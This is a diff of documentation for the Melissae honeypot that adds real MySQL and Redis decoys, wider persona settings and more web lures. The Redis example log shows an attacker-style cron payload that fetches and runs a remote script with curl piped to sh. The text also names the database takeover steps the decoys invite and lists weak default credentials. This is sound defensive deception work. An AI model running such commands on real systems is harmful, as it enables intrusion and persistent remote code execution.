@@ -1,7 +1,7 @@
 Modules
 =======
 
-Every honeypot is a container, so contributors can add new modules easily. v2.16 ships **7 native modules** and **3 CVE decoys**. None is enabled on a new sensor: you choose them with ``enable`` (see :ref:`configuring-modules`). The manager runs 3 system containers (plus Inspektor when enabled) and each sensor runs its daemon on the host.
+Every honeypot is a container, so contributors can add new modules easily. v2.17 ships **9 native modules** and **3 CVE decoys**. None is enabled on a new sensor: you choose them with ``enable`` (see :ref:`configuring-modules`). The manager runs 3 system containers (plus Inspektor when enabled) and each sensor runs its daemon on the host.
 
 .. note::
 
@@ -54,6 +54,16 @@ Summary
      - 8000
      - Isolated
      - Fake MCP server for AI agents: invented data and a bait account, nothing is executed
+   * - ``mysql``
+     - melissae_mysql, melissae_mysql_relay
+     - 3306
+     - Isolated
+     - Real MySQL server, weak credentials and invented database drawn per sensor
+   * - ``redis``
+     - melissae_redis, melissae_redis_relay
+     - 6379
+     - Isolated
+     - Real Redis server, open without a password
    * - ``cve-2026-24061``
      - melissae_cve_2026_24061
      - 23
@@ -109,25 +119,35 @@ Up to v2.9, every sensor shipped the same accounts, hostnames, web page and log 
    * - Key
      - Used for
    * - ``SHELL_HOSTNAME``
-     - Hostname of the ``ssh``, ``telnet``, ``mcp``, ``cve-2026-24061`` and ``cve-2025-55182`` containers, in the style of a cloud or VPS host (``ip-10-21-57-239``, ``srv-web-03``, ``atlas-07``, ``vmi4821937``…)
+     - Hostname of the ``ssh``, ``telnet``, ``mcp``, ``mysql``, ``redis``, ``cve-2026-24061`` and ``cve-2025-55182`` containers, in the style of a cloud or VPS host (``ip-10-21-57-239``, ``srv-web-03``, ``atlas-07``, ``vmi4821937``…)
    * - ``SHELL_USER`` / ``SHELL_PASSWORD``
-     - The weak account of ``ssh`` and ``telnet``, picked from common brute-force pairs (``admin:admin123``, ``pi:raspberry``, ``oracle:oracle``…)
+     - The weak account of ``ssh`` and ``telnet``, picked from about sixty common brute-force pairs (``admin:admin123``, ``pi:raspberry``, ``oracle:oracle``…)
    * - ``BAIT_USER`` / ``BAIT_PASSWORD``
-     - The bait account that only the ``http`` and ``mcp`` decoys give away (``svc-deploy417`` with a random password of 16 characters). ``ssh`` and ``telnet`` accept it. See :ref:`bait-account`
+     - The bait account that only the ``http`` and ``mcp`` decoys give away (``svc-deploy417``, ``ops_fra_204``… with a random password of 12 to 25 characters). ``ssh``, ``telnet``, ``mysql`` and ``redis`` accept it. See :ref:`bait-account`
    * - ``FTP_USER`` / ``FTP_PASSWORD``
      - The weak FTP account (``ftp:ftp123``, ``upload:upload``, ``backup:backup``…)
    * - ``FTP_PASV_MIN`` / ``FTP_PASV_MAX``
-     - The FTP passive port range: ten ports drawn between 30000 and 60000
+     - The FTP passive port range: 8 to 20 ports drawn between 30000 and 60000
    * - ``FTP_PASV_ADDRESS``
      - The address announced in passive replies. Filled with the sensor's public IPv4 when it has one, empty otherwise
+   * - ``MYSQL_USER`` / ``MYSQL_PASSWORD``
+     - The weak account of ``mysql``, picked from common brute-force pairs (``root:123456``, ``root:admin123``, ``dba:dba123``…). It has every right on the server
+   * - ``REDIS_PASSWORD``
+     - Empty, so that ``redis`` is open like the servers that get attacked. Set a value to ask for a password
    * - ``WEB_SITE`` / ``WEB_BRAND``
-     - The page served by the web module (``nginx-welcome``, ``maintenance``, ``coming-soon`` or ``portal``) and the company name it shows. ``mcp`` and ``cve-2025-55182`` use the same name
+     - The page served by the web module (``nginx-welcome``, ``maintenance``, ``coming-soon``, ``portal``, ``company``, ``status``, ``webmail`` or ``client-area``) and the company name it shows. ``mcp``, ``mysql``, ``redis`` and ``cve-2025-55182`` use the same name
    * - ``WEB_LURE``
-     - The secrets file that the web module leaves within reach: ``env``, ``git`` or ``mcp``, drawn among those that suit the page. Set it to ``none`` to leave no file. See :ref:`web-lure`
+     - The secrets file that the web module leaves within reach: ``env``, ``git``, ``mcp``, ``sftp``, ``compose`` or ``script``, drawn among those that suit the page. Set it to ``none`` to leave no file. See :ref:`web-lure`
+   * - ``APP_STACK``, ``APP_DATABASE``, ``APP_USER``, ``APP_PASSWORD``
+     - The application behind the site (``laravel``, ``django``, ``node``, ``symfony``, ``rails`` or ``spring``) and its database account. The ``env``, ``mcp`` and ``compose`` secrets files name it, ``mysql`` holds its tables and accepts the account, and ``redis`` holds its cache
    * - ``PERSONA_SEED``
      - A secret from which each decoy derives the details it invents (application name, order of the settings, wording, session cookie), so that nobody can compute them from the public source code
    * - ``LOGS_ROOT``
      - Where the raw honeypot logs live on the host (``/srv/docker/log``, ``/opt/stack/log``…). ``sensor/logs`` becomes a link to it, so the logs path seen from inside a container no longer names Melissae
+   * - ``SHELL_SUBNET``
+     - The addresses of the network of the shell honeypots, among those that Docker hands out by itself (``172.24.0.0/16``, ``192.168.96.0/20``…) and that the machine does not use. When another network needs them, new ones are drawn at the next start
+   * - ``SHELL_SPOOL``
+     - The name of the folder that receives the records inside the shell honeypots and the databases. A visitor can see it in the list of the mounts
 
 Show and change it from the sensor CLI:
 
@@ -144,15 +164,24 @@ Show and change it from the sensor CLI:
    FTP_PASV_MIN      56650
    FTP_PASV_MAX      56659
    FTP_PASV_ADDRESS  (unset)
+   MYSQL_USER        root
+   MYSQL_PASSWORD    admin123
+   REDIS_PASSWORD    (unset)
    WEB_SITE          maintenance
    WEB_BRAND         Oakport Networks
-   WEB_LURE          git
+   WEB_LURE          env
+   APP_STACK         laravel
+   APP_DATABASE      oakport_prod
+   APP_USER          oakport
+   APP_PASSWORD      Yp4Tn8wRc2LqZ7vK
    PERSONA_SEED      0f6b1c7d92e84a35b1d07c5e6fa92384
    LOGS_ROOT         /opt/stack/log
+   SHELL_SUBNET      172.24.0.0/16
+   SHELL_SPOOL       relay01
 
    sensor:my-sensor [6 active] > persona rotate    # draw new values, then run restart
 
-- **Edit by hand**: change a value in ``sensor/.env``, then ``restart``. The CLI checks every value before it starts the modules and refuses an invalid one (reserved user names such as ``root``, an out-of-range port, an unknown site, a ``BAIT_USER`` equal to ``SHELL_USER`` or ``FTP_USER``). Write a password that contains ``$``, ``#`` or ``\`` between single quotes (``SHELL_PASSWORD='P@ss$word'``): Docker Compose can change it otherwise, and the decoy would expect another password. The CLI refuses a value that would be changed.
+- **Edit by hand**: change a value in ``sensor/.env``, then ``restart``. The CLI checks every value before it starts the modules and refuses an invalid one (reserved user names such as ``root``, an out-of-range port, an unknown site, a ``BAIT_USER`` equal to the user of another decoy). Write a password that contains ``$``, ``#`` or ``\`` between single quotes (``SHELL_PASSWORD='P@ss$word'``): Docker Compose can change it otherwise, and the decoy would expect another password. The CLI refuses a value that would be changed.
 - ``persona rotate`` draws everything again except ``LOGS_ROOT`` and the bait account, and rewrites the web page and its secrets file. The bait account is kept because an attacker may use it long after reading it.
 - The credentials of v2.9 and older (``user:admin``, ``admin:telnet``, ``ftpuser:ftppass``) are never drawn: they are part of the public fingerprint.
 - The modules refuse to start without a persona: run them with ``melissae-sensor.sh``, not with ``docker compose`` directly.
@@ -161,17 +190,25 @@ Show and change it from the sensor CLI:
 
    Open the FTP passive range shown by ``persona`` in the sensor's firewall, next to port 21. When the sensor sits behind NAT, or has no public address of its own (cloud instance with an elastic IP), set ``FTP_PASV_ADDRESS`` to its public IPv4, otherwise clients connect to the private address and transfers fail.
 
+Each sensor also draws values that are not in ``sensor/.env``: the layout and the wording of the pages, the tables and the customers of the invented company, the names of the MCP tools, the model of the Modbus controller. They come from ``PERSONA_SEED``, so they do not change when a decoy restarts.
+
 The decoys also behave like the stock software they imitate: the web site is served by nginx itself, with its own error pages and status codes, the FTP server with vsftpd's stock banner and replies, and the shells log through the system's own syslog. Nothing in the files an attacker can read inside a container names Melissae.
+
+The source code of Melissae is public, so a file that would be the same on every sensor could be recognized by its hash. The programs that record the logins and the commands are therefore compiled **on each sensor**, with names, texts and settings drawn during the build: two sensors do not have the same ``sshd``, ``bash`` or ``vsftpd``.
+
+.. note::
+
+   No honeypot is undetectable. Someone who already has a shell and compares ``bash`` or ``sshd`` with the official package of the distribution sees that the file was modified, although nothing in it says by whom.
 
 Shell Isolation & Log Integrity
 -------------------------------
 
-The modules that hand out a shell (``ssh``, ``telnet`` and the CVE decoys) and the ``mcp`` decoy run on the ``melissae_shells`` Docker network (``172.30.1.0/24``, bridge ``melissae-sh0``):
+The modules that hand out a shell (``ssh``, ``telnet`` and the CVE decoys) and the ``mcp``, ``mysql`` and ``redis`` decoys run on the ``melissae_shells`` Docker network (bridge ``melissae-sh0``, addresses drawn for each sensor: ``SHELL_SUBNET``):
 
 - **No outbound access**: the egress firewall (``melissae-firewall.sh``) drops every connection opened from this network, so a compromised honeypot cannot be used to attack other hosts or download payloads. The ``Sensors`` page shows its state for each sensor, and ``firewall status`` shows it on the sensor.
 - **No container-to-container traffic** on the network.
 - **Logs out of the attacker's reach**: the authentication log and ``/dev/log`` cannot be written by the session user, and the client IP comes from the connection itself, never from reverse DNS (an attacker controls their own PTR record).
-- **Commands attributed to real logins**: the shells send each command through syslog (facility ``local6``) to ``commands.log``, and the sensor accepts a command only from an IP that logged in to the same module within the last 24 hours, so forged lines cannot blame an arbitrary address. Authentication lines are only accepted from root-owned processes, so the session user cannot forge a login.
+- **Commands attributed to real logins**: ``bash`` itself sends each command through syslog to ``commands.log``, and the sensor accepts a command only from an IP that logged in to the same module within the last 24 hours, so forged lines cannot blame an arbitrary address. Authentication lines are only accepted from root-owned processes, so the session user cannot forge a login.
 
 .. warning::
 
@@ -182,12 +219,14 @@ The modules that hand out a shell (``ssh``, ``telnet`` and the CVE decoys) and t
 Command Recording
 -----------------
 
-The ``ssh``, ``telnet`` and ``cve-2026-24061`` decoys record what the attacker sends to the shell, each command as one ``kind: command`` event:
+The ``ssh``, ``telnet`` and ``cve-2026-24061`` decoys record what the attacker sends to the shell, each command as one ``kind: command`` event. The recording is compiled inside ``bash``: there is no setting to read or to remove, and ``/etc/profile``, ``/etc/bash.bashrc`` and the environment are those of Ubuntu.
+
+What is recorded:
 
 - the commands typed at the prompt, including after ``sh``, which is bash in these decoys. A command sent several times in a row gives one event each time, and a loop is recorded once, as it was typed;
-- over SSH, the commands sent without a terminal (``ssh host 'uname -a; id'``) and the scripts sent to the shell on its standard input, line by line;
+- over SSH, the commands sent without a terminal (``ssh host 'uname -a; id'``) and the scripts sent to the shell on its standard input, line by line, up to 200 lines per shell;
 - a command that is still running when the session ends;
-- the commands typed after the attacker turned the shell history off (``HISTSIZE=0``, ``set +o history``).
+- the commands typed after the attacker turned the shell history off (``HISTSIZE=0``, ``set +o history``), or in a shell started without its settings (``bash --norc``, ``env -i bash``).
 
 Two things are only seen from the outside:
 
@@ -220,6 +259,15 @@ Every decoy container runs with ``no-new-privileges``, so a process cannot gain 
    * - melissae_mcp
      - 256 MB
      - 192
+   * - melissae_mysql
+     - 512 MB
+     - 256
+   * - melissae_redis
+     - 256 MB
+     - 256
+   * - melissae_mysql_relay, melissae_redis_relay
+     - 256 MB
+     - 32
    * - melissae_cve_2025_55182
      - 256 MB
      - 256
@@ -258,7 +306,7 @@ Every module produces events with the same core fields:
      "sensor_id": "dmz-paris-01"
    }
 
-Optional fields: ``user``, ``password`` (login attempts over SSH, Telnet, FTP and the web sign-in page), ``path``, ``user-agent``, ``port``, ``status`` (HTTP status code), ``cve`` (CVE decoys), ``client`` (name and version declared by an MCP client), ``body`` (body of a web request), ``sha256``, ``size`` and ``file_type`` (:ref:`dropped files <file-capture>`), ``bait`` (name of the bait account, when the event gave it away or used it) and ``kind``: ``command`` for a command sent to a shell, run through a CVE or for an MCP tool call, ``bait`` for a login attempt with the bait account, ``lure`` for a request that got the secrets file of the web decoy, ``file`` for a dropped file. ``sensor_id`` is added by the manager from the sensor's certificate. All of these fields can be searched in :ref:`MQL <mql>`.
+Optional fields: ``user``, ``password`` (login attempts over SSH, Telnet, FTP, MySQL, Redis and the web sign-in page), ``path``, ``user-agent``, ``port``, ``status`` (HTTP status code), ``cve`` (CVE decoys), ``client`` (name and version declared by an MCP client), ``body`` (body of a web request), ``sha256``, ``size`` and ``file_type`` (:ref:`dropped files <file-capture>`), ``bait`` (name of the bait account, when the event gave it away or used it) and ``kind``: ``command`` for a command sent to a shell, run through a CVE, for a database query or for an MCP tool call, ``bait`` for a login attempt with the bait account, ``lure`` for a request that got the secrets file of the web decoy, ``file`` for a dropped file. ``sensor_id`` is added by the manager from the sensor's certificate. All of these fields can be searched in :ref:`MQL <mql>`.
 
 Bytes that cannot be displayed are written as ``\x16``. A port scanner such as Nmap sends probes for many protocols to every port, so a web decoy records lines like ``\x16\x03\x01…`` with the action ``INVALID``: this is normal. ``http``, ``cve-2021-41773`` and ``cve-2025-55182`` all give events with the protocol ``http``, as does ``mcp`` for the requests that are not MCP. An event does not say which of them received the request.
 
@@ -267,9 +315,10 @@ Bytes that cannot be displayed are written as ``\x16``. A port scanner such as N
 Password Capture
 ----------------
 
-The ``ssh``, ``telnet`` and ``ftp`` modules, and the sign-in page of the ``http`` module, record the **username and password of every login attempt**, accepted or not. ``cve-2026-24061`` only records the usernames of its failed logins. To do so, the images of ``ssh``, ``telnet`` and ``ftp`` build OpenSSH, vsftpd and the Telnet server from the sources of the distribution with a small patch, kept in ``modules/logins/``. The behaviour seen by the attacker does not change.
+The ``ssh``, ``telnet``, ``ftp``, ``mysql`` and ``redis`` modules, and the sign-in page of the ``http`` module, record the **username and password of every login attempt**, accepted or not. ``cve-2026-24061`` only records the usernames of its failed logins. To do so, the images of ``ssh``, ``telnet`` and ``ftp`` build OpenSSH, vsftpd and the Telnet server from the sources of the distribution with a small patch, kept in ``modules/logins/``. The behaviour seen by the attacker does not change.
 
 - **Exact values**: what the attacker typed is kept as is, up to 128 bytes over SSH, Telnet and FTP. Unprintable characters are shown escaped (``\x1b``), and an empty password is recorded as empty.
+- **MySQL**: the relay reads the password that the client sends. A few old clients only send a fingerprint of it: the password is then recorded when it is a common one, otherwise the event holds the username alone.
 - **No forged entries**: the values are encoded in the raw logs, so a username or password that imitates a log line cannot create a false event.
 - **Where they appear**: in the insights, the attacker's profile, the search and its JSON export, and the evidence of the campaigns.
 - **Where they never appear**: in the :doc:`integration API <api>`, the STIX exports, the :doc:`notifications` and :doc:`Inspektor <inspektor>`.
@@ -294,7 +343,7 @@ The setting is specific to each sensor. Passwords already recorded stay until th
 Dropped Files
 -------------
 
-Each file that an attacker leaves on the ``ssh``, ``telnet`` or ``ftp`` decoy gives an event, whether it was uploaded, copied with ``scp`` or ``sftp``, or written from the shell:
+Each file that an attacker leaves on the ``ssh``, ``telnet``, ``ftp`` or ``mysql`` decoy gives an event, whether it was uploaded, copied with ``scp`` or ``sftp``, written from the shell or by a query (``INTO DUMPFILE``):
 
 .. code-block:: json
 
@@ -310,15 +359,15 @@ Each file that an attacker leaves on the ``ssh``, ``telnet`` or ``ftp`` decoy gi
      "file_type": "elf-aarch64"
    }
 
-- **Only the description leaves the sensor**: name, size, type and SHA-256. The files themselves are never sent to the manager. Files dropped over SSH and Telnet disappear when their container restarts. Those uploaded over FTP stay in ``modules/ftp/server/``: treat them as malware.
+- **Only the description leaves the sensor**: name, size, type and SHA-256. The files themselves are never sent to the manager. Files dropped over SSH, Telnet and MySQL disappear when their container restarts. Those uploaded over FTP stay in ``modules/ftp/server/``: treat them as malware.
 - **File type**: read from the content, not from the name: ``elf-x86_64``, ``elf-arm``, ``elf-mips``…, ``script``, ``pe``, ``php``, archives, ``text``…
 - **Detection**: a program or a script raises MLS030 (critical). The attackers that drop the same file, whatever its name, are linked in a :ref:`campaign <campaigns>`. Search for one with ``sha256:<hash>``.
 - **Nothing shows inside the decoy**: the files are read from another container, without changing their access time.
 - **What is left out**: empty files, the shell history, and copies of the programs that the decoy ships (``cp /bin/sh /tmp/x``).
 
-**Who dropped it.** All the visitors of a decoy share the same account, so the sensor looks for proof, in this order: the log of the FTP or SFTP transfer, a command that names the file, then the only address connected at that time. Without any proof, **no event is sent**: the file stays in ``files/files.log`` on the sensor, and the daemon log says how many files had no certain author.
+**Who dropped it.** All the visitors of a decoy share the same account, so the sensor looks for proof, in this order: the log of the FTP or SFTP transfer, a command that names the file, then the only address connected at that time. For MySQL, only a query that names the file counts. Without any proof, **no event is sent**: the file stays in ``files/files.log`` on the sensor, and the daemon log says how many files had no certain author.
 
-**Limits.** A sensor identifies up to 240 files per minute for each decoy. During a flood, the files above that number are not recorded and the log of ``melissae_guard`` says so. The CVE decoys are not covered.
+**Limits.** A sensor identifies up to 240 files per minute for each decoy. During a flood, the files above that number are not recorded and the log of ``melissae_guard`` says so. The CVE and Redis decoys are not covered: what an attacker writes through Redis is in the recorded commands.
 
 Web
 ---
@@ -348,7 +397,7 @@ Web
 
 - nginx serves the site by itself, with its stock behaviour: its own error pages and ``405`` for unsupported methods. Its configuration lives in ``modules/web/conf``.
 - **Request bodies** are recorded in ``body``, whatever the path. They are shown in the search and its JSON export, never in the integration API, the STIX exports, the alerts or Inspektor.
-- **Sign-in page**: a sensor whose ``WEB_SITE`` is ``portal`` shows a sign-in form that works. It refuses every account, bait account included, with the same answer and the same delay. Each attempt is recorded as a login (see :ref:`password-capture`), and five within five minutes raise MLS031. The container behind it has no outbound access.
+- **Sign-in page**: a sensor whose ``WEB_SITE`` is ``portal``, ``webmail`` or ``client-area`` shows a sign-in form that works. Its address and the names of its fields are drawn. It refuses every account, bait account included, with the same answer and the same delay. Each attempt is recorded as a login (see :ref:`password-capture`), and five within five minutes raise MLS031. The container behind it has no outbound access.
 - Every request is recorded, whatever its method. A line that is not valid HTTP (a TLS handshake or a binary probe sent to port 80, for example) is recorded with the action ``INVALID`` and its raw content in ``path``.
 - The site is the content of ``sensor/persona/web/``, written from the persona (``WEB_SITE``, ``WEB_BRAND``, ``WEB_LURE``). To expose your own website, replace the files in that folder: they are kept until the next ``persona rotate``. Set ``WEB_LURE=none`` if the secrets file does not suit your site.
 
@@ -368,13 +417,22 @@ Scanners look for configuration files left on web servers. The web decoy leaves 
      - Drawn for the sites
    * - ``env``
      - The ``/.env`` file of an application
-     - ``maintenance``, ``coming-soon``, ``portal``
+     - ``maintenance``, ``coming-soon``, ``portal``, ``status``, ``webmail``, ``client-area``
    * - ``git``
      - The ``/.git/`` folder of the site: a complete repository that tools such as git-dumper rebuild. The account is in the address of the remote (``/.git/config``)
-     - ``nginx-welcome``, ``maintenance``, ``coming-soon``
+     - ``nginx-welcome``, ``maintenance``, ``coming-soon``, ``company``, ``status``
    * - ``mcp``
      - The configuration of an AI coding tool (``mcp.json``), which gives access to the server
-     - ``coming-soon``
+     - ``coming-soon``, ``company``, ``status``
+   * - ``sftp``
+     - The settings of a code editor that publishes the site (``.vscode/sftp.json``, ``sftp-config.json`` or ``.ftpconfig``)
+     - ``coming-soon``, ``company``, ``webmail``, ``client-area``
+   * - ``compose``
+     - The Docker Compose file of the application
+     - ``maintenance``, ``portal``, ``status``, ``client-area``
+   * - ``script``
+     - A script that copies or publishes the site
+     - ``nginx-welcome``, ``maintenance``, ``company``
    * - ``none``
      - Nothing
      - Never drawn: set it by hand
@@ -383,7 +441,7 @@ A sensor that exposed everything at once would look like a trap, so the other fi
 
 - the content is drawn for each sensor, and dated like an old site;
 - every visitor gets the same content, so comparing two connections shows nothing;
-- it holds no cloud or payment key: anyone can test such a key with its provider and see that it is false. The only secret that works is the bait account.
+- it holds no cloud or payment key: anyone can test such a key with its provider and see that it is false. The only secrets that work are the bait account and, in ``env``, ``mcp`` and ``compose``, the database account of the application, which the ``mysql`` decoy accepts.
 
 A request that gets the file has ``kind: lure`` and raises MLS032. Automated scanners do this all day long, so the score is moderate: what matters is the login that may follow, which raises MLS028.
 
@@ -467,9 +525,9 @@ Modbus
      {"protocol": "modbus", "ip": "203.0.113.7", "action": "Write attempt - Write Multiple Registers"}
    ]
 
-- **PLC emulation**: Siemens S7-1200 (default) or Schneider Electric M340; change the profile in ``modules/modbus/Dockerfile``.
-- **Randomized identifiers**: serial numbers and firmware versions change at each start.
-- **Siemens profile**: S7-xxxxxx serials, V3.x–V4.x firmware, 1000 registers. **Schneider profile**: M340-xxxxx-X serials, V2.x–V3.x firmware, 2000 registers.
+- **One device per sensor**: a Schneider Electric controller (M340, M580, M221, M241, Premium, Quantum), a Schneider power meter, or a Siemens controller, drawn from ``PERSONA_SEED``. Its model and firmware version stay the same after a restart, as on real hardware.
+- **Identification**: the device answers the standard identification request (function 43) with its vendor, model and version. The Siemens one answers that it does not know this function, as the Modbus server of these controllers does.
+- **Values that live**: many registers are empty, some are fixed settings, and the measures move slowly. A value written by an attacker stays until the restart.
 - Write attempts trigger rule MLS007 (ICS tampering).
 - The decoy serves up to 32 connections per address and 512 in total. The next ones are closed and recorded as ``Connection refused - Too many connections``.
 
@@ -542,7 +600,7 @@ MCP
 
 The Model Context Protocol (MCP) is how AI agents reach external tools: databases, files, internal services. A server left open on the Internet gives these tools to anyone. This decoy imitates one, to record who looks for them and what they do with them.
 
-It listens on port 8000 and answers like a server built with the official Python SDK, on ``/mcp`` (current transport) and ``/sse`` (older one). It offers five tools:
+It listens on port 8000 and answers like a server built with the official Python SDK, on ``/mcp`` (current transport) and ``/sse`` (older one). It offers five to seven tools. Their names, descriptions and arguments are drawn, so ``run_query`` is ``execute_sql`` or ``db_query`` on another sensor:
 
 .. list-table::
    :header-rows: 1
@@ -551,13 +609,15 @@ It listens on port 8000 and answers like a server built with the official Python
    * - Tool
      - What it answers
    * - ``list_tables``, ``run_query``
-     - A read-only database with customers, invoices, jobs and staff. ``run_query`` returns at most 50 rows
+     - A read-only database with customers, invoices, jobs and staff. The highest number of rows is drawn, between 20 and 500
    * - ``list_files``, ``read_file``
-     - A few operations files: a README, an inventory, a backup playbook and a customer report
+     - A few operations files, with an inventory of the servers among them
    * - ``list_servers``
      - The servers of the company, with the user name used to reach them
+   * - ``describe_table``, ``search_files``
+     - The columns of a table, and a search in the files. Only on some sensors
 
-**Nothing is executed**: every answer is invented, and drawn from the persona, so each sensor shows different data. A query that would change the database gets the error of a read-only PostgreSQL.
+**The data is invented, the database is real**: the queries run on a small SQLite database kept in memory, filled with the company of the persona. Joins, functions and errors are therefore those of SQLite. Nothing can be changed: writing, attaching a file or loading an extension is refused, and a query is stopped after 1.5 seconds. The files and the servers exist only as text: no tool runs a command.
 
 .. code-block:: json
 
@@ -580,28 +640,117 @@ To check the decoy after enabling it:
    curl -s http://<sensor-ip>:8000/mcp \
      -H 'Content-Type: application/json' \
      -H 'Accept: application/json, text/event-stream' \
-     -d '{"jsonrpc":"2.0","id":1,"method":"tools/call","params":{"name":"read_file","arguments":{"path":"inventory.ini"}}}'
+     -d '{"jsonrpc":"2.0","id":1,"method":"tools/list"}'
 
-Then look for ``protocol:mcp`` in the search, and for MLS027 in the alerts.
+The answer gives the names of the tools and of their arguments on this sensor. Send the request again with ``tools/call`` and one of them, for example ``"method":"tools/call","params":{"name":"list_tables","arguments":{}}``. Then look for ``protocol:mcp`` in the search, and for MLS027 in the alerts.
+
+.. _mysql-decoy:
+
+MySQL
+-----
+
+.. list-table::
+   :header-rows: 1
+   :widths: 20 30 30
+
+   * - Type
+     - Image
+     - Container
+   * - MySQL server
+     - ubuntu:24.04 + mysql-server 8.0 (built locally)
+     - melissae_mysql
+   * - Relay
+     - ubuntu:24.04 with a small Python relay (built locally)
+     - melissae_mysql_relay
+
+A **real MySQL server**, as Ubuntu ships it: versions, errors and system tables are the usual ones. The attacker reaches it through a relay, which records the logins and the queries and passes everything on. The relay shares the network of the server and nothing else: an attacker who takes the server sees neither the relay nor the logs.
+
+Three accounts open it: the weak one (``MYSQL_USER``), the :ref:`bait account <bait-account>`, and the one of the application (``APP_USER``), which only sees its own database. This database holds the customers, invoices, jobs and staff of the company invented for the sensor, in the tables of a Laravel, Django, Node, Symfony, Rails or Spring application. The ``mcp`` decoy shows the same company.
+
+.. code-block:: json
+
+   [
+     {"protocol": "mysql", "ip": "203.0.113.21", "action": "Login successful", "user": "root", "password": "admin123", "port": 46382},
+     {"protocol": "mysql", "ip": "203.0.113.21", "action": "show databases", "user": "root", "kind": "command", "port": 46382},
+     {"protocol": "mysql", "ip": "203.0.113.21", "action": "drop database oakport_prod", "user": "root", "kind": "command", "port": 46382}
+   ]
+
+- Writing files (``INTO OUTFILE``, ``INTO DUMPFILE``) and loading functions from a library work, as on a badly configured server: attackers look for that. The files are identified (see :ref:`file-capture`).
+- A login with the right password for a database that no longer exists counts as successful, although the server then refuses the connection.
+- See `What Both Databases Share`_ for the limits and the renewal of the data.
+
+Detection: MLS033 (brute force), MLS034 (login), MLS036 (takeover) and MLS037 (destruction or ransom).
+
+.. _redis-decoy:
+
+Redis
+-----
+
+.. list-table::
+   :header-rows: 1
+   :widths: 20 30 30
+
+   * - Type
+     - Image
+     - Container
+   * - Redis server
+     - ubuntu:24.04 + redis-server 7.0 (built locally)
+     - melissae_redis
+   * - Relay
+     - python:3.13-slim with a small Python relay (built locally)
+     - melissae_redis_relay
+
+A **real Redis server**, open without a password and filled with the cache of the same application. It works like the MySQL decoy: a relay records everything and passes it on.
+
+.. code-block:: json
+
+   [
+     {"protocol": "redis", "ip": "203.0.113.28", "action": "config set dir /var/spool/cron", "kind": "command", "port": 40112},
+     {"protocol": "redis", "ip": "203.0.113.28", "action": "set backup1 \"*/5 * * * * curl -fsSL http://files.example.net/init.sh | sh\"", "kind": "command", "port": 40112}
+   ]
+
+- ``CONFIG SET dir``, ``MODULE``, ``EVAL`` and ``SLAVEOF`` are allowed, and the folders that attackers aim at (``/var/spool/cron``, ``/root/.ssh``) can be written. No cron and no SSH server read them.
+- An open Redis accepts **any** password for the user ``default``: a successful login proves nothing there, so no rule is based on it.
+- ``SLAVEOF`` and ``MODULE LOAD`` do not reach the server of the attacker, since the decoy has no outbound access. The command and the address are recorded, not the file that would have followed.
+
+Detection: MLS033 (brute force), MLS035 (data or settings changed), MLS036 (takeover) and MLS037 (destruction).
+
+What Both Databases Share
+^^^^^^^^^^^^^^^^^^^^^^^^^
+
+- **The data is made again** when the module starts, then after 30 minutes without a visitor if someone changed it. Otherwise, a database emptied by one attacker would stay empty for the next ones. A server that is never left alone is renewed after six hours, at the first quiet minute. More than 1 GB of data also triggers a renewal.
+- **A stopped server comes back**: ``SHUTDOWN`` or a crash restarts it within seconds.
+- **Limits**: an address can hold 30 connections, out of 140 for each decoy. The first 500 commands of a connection are recorded, then one event gives the number of the others. Of a very long query, the beginning and the end are kept.
+- The settings that a visitor can read (cache sizes, connection limits…) are drawn from the persona, so two sensors differ. They do not change when the decoy restarts.
+
+To check the decoys after enabling them:
+
+.. code-block:: bash
+
+   mysql -h <sensor-ip> -u root -p -e 'SHOW DATABASES'   # account shown by "persona"
+   redis-cli -h <sensor-ip> INFO server
+
+Then look for ``protocol:mysql`` and ``protocol:redis`` in the search.
 
 .. _bait-account:
 
 Bait Account
-^^^^^^^^^^^^
+------------
 
 Each sensor draws a **bait account** (``BAIT_USER`` / ``BAIT_PASSWORD``) that exists nowhere else. Two decoys give it away:
 
 - ``http``, in its :ref:`secrets file <web-lure>`;
-- ``mcp``: ``inventory.ini`` contains the user name and the password, and ``list_servers`` the user name only.
+- ``mcp``: the inventory of the servers contains the user name and the password, and ``list_servers`` the user name only.
 
-The ``ssh`` and ``telnet`` decoys **of the same sensor** accept it and open a shell. Enable at least one of them next to ``http`` or ``mcp``:
+The ``ssh``, ``telnet``, ``mysql`` and ``redis`` decoys **of the same sensor** accept it. Enable at least one of them next to ``http`` or ``mcp``:
 
 .. code-block:: text
 
    sensor:my-sensor [0 active] > enable http mcp ssh
    sensor:my-sensor [0 active] > start
 
-- Every login attempt with this user name over SSH, Telnet, FTP or the web sign-in page is recorded with ``kind: bait``, accepted or not, and raises MLS028. Brute-force lists do not contain such a name: the attacker almost certainly read the decoy, or got the account from someone who did.
+- Every login attempt with this user name over SSH, Telnet, FTP, MySQL, Redis or the web sign-in page is recorded with ``kind: bait``, accepted or not, and raises MLS028. Brute-force lists do not contain such a name: the attacker almost certainly read the decoy, or got the account from someone who did.
+- The :ref:`secrets file <web-lure>` can also name the database account of the application (``APP_USER``). A MySQL login accepted with it counts as a use of the bait account.
 - The attacker's profile shows when the account was read and used. When a single address read it and another one uses it, both are linked in a :ref:`campaign <campaigns>`. When two to five had read it, it only counts as a supporting link. Beyond five it links nobody: too many scanners have it.
 - To find every address that read or used it, search for ``bait:svc-deploy417``. ``kind:bait`` only finds its use.
 - The password is treated like the others: see :ref:`password-capture`.
@@ -712,11 +861,11 @@ CVE-2025-55182: React2Shell
    * - Port
      - 80
    * - Image
-     - node:20-slim with a small Python server (built locally). It contains no vulnerable version of React or Next.js
+     - node:20-slim with a small Python server (built locally). It contains no vulnerable version of React or Next.js, only recordings of what they answer
 
 **Vulnerability**: React Server Components deserialize the requests sent to Server Functions without checking them. A forged request makes the server run the attacker's code, without any account.
 
-**What the decoy does**: it answers like a Next.js 15.0.3 site, with a sign-in page that shows the company name of the persona (``WEB_BRAND``). The server is not vulnerable itself. It recognizes the exploit, extracts the system commands it carries, really runs them in the container as the user ``nextjs``, and sends their output back where the exploit expects it. The attacker can therefore go on after the exploitation.
+**What the decoy does**: it answers like a Next.js site, in one of 14 vulnerable versions from 15.0.3 to 16.0.5, drawn for each sensor, with a sign-in page that shows the company name of the persona (``WEB_BRAND``). The server is not vulnerable itself. It recognizes the exploit, extracts the system commands it carries, really runs them in the container as the user ``nextjs``, and sends their output back where the exploit expects it. The attacker can therefore go on after the exploitation.
 
 A request that carries the exploit produces an event tagged with the CVE. When it contains commands, an additional ``kind: command`` event shows them:
 
